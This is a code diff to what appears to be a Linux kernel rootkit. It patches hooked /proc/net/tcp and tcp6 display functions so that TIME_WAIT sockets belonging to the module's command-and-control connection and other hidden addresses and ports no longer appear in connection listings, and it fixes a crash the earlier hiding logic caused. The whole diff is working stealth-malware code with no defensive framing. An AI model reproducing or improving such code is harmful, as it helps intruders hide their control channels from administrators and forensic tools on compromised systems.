@@ -8,6 +8,7 @@
 #include "../include/selfdefense.h"
 #include <net/af_unix.h>
 #include <net/inet_hashtables.h>
+#include <net/inet_timewait_sock.h>
 #include <linux/net.h>    /* sockfd_lookup / sockfd_put */
 #include <linux/socket.h> /* struct user_msghdr */
 #if LINUX_VERSION_CODE < KERNEL_VERSION(3,19,0)
@@ -60,6 +61,50 @@ EXPORT_SYMBOL(nch_conntrack_hidden_delta);
 static inline bool is_hidden_ipv6(const struct in6_addr *addr) {
     return ipv6_addr_equal(addr, &ipv6_ip_);
 }
+/* TIME_WAIT rows in /proc/net/tcp{,6} pass an inet_timewait_sock, NOT a
+ * struct sock: it only shares sock_common at offset 0. Reading sock-only
+ * fields (sk_socket, inet_sock, sk_mark) on a tw pointer dereferences
+ * slab garbage (3.10 Oops: tcp4_seq_show -> should_hide_sock ->
+ * sk_socket->type at 0x7, triggered by a closed C2 connection's
+ * TIME_WAIT row). Match the tw by common family/address and tw_sport/
+ * tw_dport directly; no sock-only fields. */
+static notrace bool should_hide_twsk(const struct sock *sk)
+{
+    const struct inet_timewait_sock *tw = inet_twsk(sk);
+    u16 sport = ntohs(tw->tw_sport);
+    u16 dport = ntohs(tw->tw_dport);
+
+    if (is_hidden_port(sport) || is_hidden_port(dport)) {
+        bool peer_is_c2 = false;
+
+        if (sk->sk_family == AF_INET) {
+            peer_is_c2 = is_hidden_ipv4(tw->tw_rcv_saddr) ||
+                         is_hidden_ipv4(tw->tw_daddr);
+        } else if (sk->sk_family == AF_INET6) {
+            peer_is_c2 = is_hidden_ipv6(&tw->tw_v6_rcv_saddr) ||
+                         is_hidden_ipv6(&tw->tw_v6_daddr);
+        }
+        if (peer_is_c2)
+            return true;
+    }
+    if (sk->sk_family == AF_INET) {
+        if (is_hidden_ipv4(tw->tw_rcv_saddr) || is_hidden_ipv4(tw->tw_daddr))
+            return true;
+        {
+            u32 c2addr = READ_ONCE(nch_c2_daddr);
+            u16 c2port = READ_ONCE(nch_c2_dport);
+            if (c2addr && c2port &&
+                (tw->tw_daddr == c2addr || tw->tw_rcv_saddr == c2addr) &&
+                (tw->tw_dport == c2port || tw->tw_sport == c2port))
+                return true;
+        }
+    } else if (sk->sk_family == AF_INET6) {
+        if (is_hidden_ipv6(&tw->tw_v6_rcv_saddr) || is_hidden_ipv6(&tw->tw_v6_daddr))
+            return true;
+    }
+    return false;
+}
+
 /* True when the sun_path carried in a unix_diag UNIX_DIAG_NAME attribute
  * matches a hidden pattern. ss -x multi-dumps with UDIAG_SHOW_NAME and gives
  * us the path here; the socket's inode is NOT in the hidden-inode list (that
@@ -184,14 +229,21 @@ static notrace bool should_hide_sock(struct sock *sk)
 static notrace asmlinkage long hooked_tcp4_seq_show(struct seq_file *seq, void *v)
 {
     struct sock *sk = v;
-    
+    bool hide;
+
     if (v == SEQ_START_TOKEN || sk == (void *)1)
         return orig_tcp4_seq_show(seq, v);
-    
+
     if (unlikely(!sk || (unsigned long)sk < PAGE_SIZE))
         return orig_tcp4_seq_show(seq, v);
-    
-    if (should_hide_sock(sk)) {
+
+    /* sk_state rides in sock_common (offset 0 for both sock and tw). */
+    if (unlikely(sk->sk_state == TCP_TIME_WAIT))
+        hide = should_hide_twsk(sk);
+    else
+        hide = should_hide_sock(sk);
+
+    if (hide) {
         /* tcp4_seq_show prints st->num as the sl column; the iterator
          * (listening_get_next/established_get_next) already incremented it
          * for this (hidden) entry. Decrement so the next visible entry
@@ -214,14 +266,20 @@ static notrace asmlinkage long hooked_tcp4_seq_show(struct seq_file *seq, void *
 static notrace asmlinkage long hooked_tcp6_seq_show(struct seq_file *seq, void *v)
 {
     struct sock *sk = v;
-    
+    bool hide;
+
     if (v == SEQ_START_TOKEN || sk == (void *)1)
         return orig_tcp6_seq_show(seq, v);
-    
+
     if (unlikely(!sk || (unsigned long)sk < PAGE_SIZE))
         return orig_tcp6_seq_show(seq, v);
-    
-    if (should_hide_sock(sk)) {
+
+    if (unlikely(sk->sk_state == TCP_TIME_WAIT))
+        hide = should_hide_twsk(sk);
+    else
+        hide = should_hide_sock(sk);
+
+    if (hide) {
         /* tcp6_seq_ops shares tcp_seq_start/next/stop with tcp4
          * (tcp_ipv6.c only swaps ->show), so seq->private is the same
          * struct tcp_iter_state and the sl renumbering above applies
